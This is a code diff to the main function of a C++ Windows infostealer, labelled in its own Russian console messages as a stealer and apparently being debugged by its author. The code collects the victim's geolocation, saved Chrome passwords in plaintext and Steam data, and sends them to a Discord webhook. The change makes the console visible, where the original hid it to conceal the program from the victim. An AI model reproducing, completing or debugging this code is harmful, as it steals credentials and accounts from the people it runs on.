@@ -283,16 +283,27 @@ void SendChunked(const std::string& title, const std::vector<std::string>& lines
 }
 
 int main() {
-    ShowWindow(GetConsoleWindow(), SW_HIDE);
+    // Оставляем консоль видимой для отладки!
+    SetConsoleOutputCP(1251); // Чтобы русский текст не был кракозябрами
+    std::cout << "--- СТАРТ СТИЛЕРА ---\n";
 
-    SendToDiscord("{\"content\":\"**Location**\\n```\\n" + JsonEscape(GetGeo()) + "\\n```\"}");
-    Sleep(500);
+    std::cout << "[+] Собираем гео...\n";
+    std::string geo = GetGeo();
+    std::cout << "[+] Гео: " << geo << "\n";
+    SendToDiscord("{\"content\":\"**Location**\\n```\\n" + JsonEscape(geo) + "\\n```\"}");
+    Sleep(1000);
 
+    std::cout << "[+] Читаем Chrome...\n";
     auto logins = ReadChromeLogins();
+    std::cout << "[+] Найдено паролей: " << logins.size() << "\n";
     if (!logins.empty()) SendChunked("Chrome Passwords (plaintext)", logins);
 
+    std::cout << "[+] Читаем Steam...\n";
     auto steam = ReadSteam();
+    std::cout << "[+] Найдено Steam: " << steam.size() << "\n";
     if (!steam.empty()) SendChunked("Steam", steam);
 
+    std::cout << "\n--- РАБОТА ЗАВЕРШЕНА. Нажми Enter для выхода. ---\n";
+    std::cin.get();
     return 0;
 }
